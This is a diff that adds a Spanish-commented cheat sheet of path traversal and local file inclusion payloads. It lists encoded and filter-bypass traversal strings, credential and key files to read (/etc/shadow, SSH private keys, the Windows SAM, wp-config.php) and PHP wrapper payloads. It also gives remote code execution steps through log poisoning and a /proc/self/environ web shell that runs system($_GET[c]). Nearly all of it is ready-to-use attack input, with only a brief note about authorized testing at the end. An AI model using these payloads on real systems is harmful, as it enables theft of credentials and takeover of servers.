@@ -1,0 +1,123 @@
+# Payloads Path Traversal / LFI
+
+# === LINUX ===
+../etc/passwd
+../../etc/passwd
+../../../etc/passwd
+../../../../etc/passwd
+../../../../../../etc/passwd
+../../../../../../../../../../etc/passwd
+/etc/passwd
+/etc/passwd%00      # null byte (PHP < 5.3.4)
+/etc/shadow         # requiere root, normalmente no
+
+# === DOBLE PUNTO BYPASS ===
+....//....//etc/passwd
+....\\....\\etc\\passwd
+..//..//etc/passwd
+....////etc/passwd
+
+# === URL-ENCODED ===
+..%2fetc%2fpasswd
+%2e%2e%2fetc%2fpasswd
+..%252fetc%252fpasswd          # double URL encode
+..%5cetc%5cpasswd              # backslash encoded
+%c0%aeetc%2fpasswd             # overlong UTF-8
+
+# === WINDOWS ===
+..\..\..\windows\win.ini
+..\..\..\boot.ini
+C:\windows\system32\drivers\etc\hosts
+..%5c..%5c..%5cwindows%5cwin.ini
+
+# === ARCHIVOS INTERESANTES LINUX ===
+/etc/passwd
+/etc/shadow
+/etc/hosts
+/etc/resolv.conf
+/etc/issue
+/etc/group
+/etc/crontab
+/etc/network/interfaces
+/etc/apache2/apache2.conf
+/etc/apache2/sites-enabled/000-default.conf
+/etc/nginx/nginx.conf
+/etc/mysql/my.cnf
+/etc/php/8.2/fpm/php.ini
+/proc/self/environ          # variables de entorno del proceso PHP
+/proc/self/cmdline
+/proc/self/status
+/proc/self/maps
+/proc/self/fd/0
+/proc/cpuinfo
+/proc/version
+/var/log/apache2/access.log
+/var/log/apache2/error.log
+/var/log/nginx/access.log
+/var/log/auth.log
+/var/log/mail.log
+/var/spool/cron/crontabs/root
+/home/<user>/.bash_history
+/home/<user>/.ssh/id_rsa
+/home/<user>/.ssh/authorized_keys
+/root/.ssh/id_rsa
+/var/www/html/wp-config.php
+
+# === ARCHIVOS INTERESANTES WINDOWS ===
+C:\inetpub\wwwroot\web.config
+C:\Windows\System32\drivers\etc\hosts
+C:\Windows\System32\config\SAM     # requiere alta privilegio
+C:\Windows\System32\config\SYSTEM
+C:\Windows\repair\sam
+C:\Windows\repair\system
+C:\Windows\debug\NetSetup.log
+C:\Windows\win.ini
+C:\boot.ini
+C:\Users\<user>\NTUSER.DAT
+C:\xampp\apache\conf\httpd.conf
+
+# === LFI A RCE (via log poisoning) ===
+# 1. Inyectar payload en User-Agent / Referer:
+#    curl -A "<?php phpinfo(); ?>" http://target/
+# 2. Hacer LFI sobre log:
+#    ?file=/var/log/apache2/access.log
+# 3. Log incluido → PHP ejecuta payload
+
+# === LFI VIA SESSION ===
+# 1. Establecer valor en sesión que contenga payload PHP
+# 2. LFI sobre /var/lib/php/sessions/sess_<SID>
+
+# === LFI VIA /proc/self/environ ===
+# Si entries CGI están expuestos:
+?file=/proc/self/environ
+# Y enviar HTTP request con User-Agent="<?php system($_GET[c]); ?>"
+# Luego: ?file=/proc/self/environ&c=id
+
+# === PHP WRAPPERS COMBINADOS CON LFI ===
+php://filter/convert.base64-encode/resource=index.php
+php://filter/read=convert.base64-encode/resource=wp-config.php
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==
+expect://id
+file:///etc/passwd
+phar://uploaded.jpg
+zip://uploaded.zip#shell.php
+
+# === NULL BYTE (PHP < 5.3.4) ===
+?file=../../etc/passwd%00.jpg
+
+# === BYPASS DE FILTROS COMUNES ===
+# Si filtra '..':
+....//etc/passwd
+..%c0%afetc/passwd
+
+# Si exige extensión:
+../../etc/passwd%00.png
+../../etc/passwd%2300.png
+
+# Si filtra '/':
+..%2f..%2fetc%2fpasswd
+
+# Notas:
+# - Empezar con archivos universales (/etc/passwd, /etc/hosts)
+# - Si LFI confirmado → intentar RCE vía log poisoning solo en localhost autorizado
+# - Documentar cada archivo accedido (sin extraer contenido sensible completo)
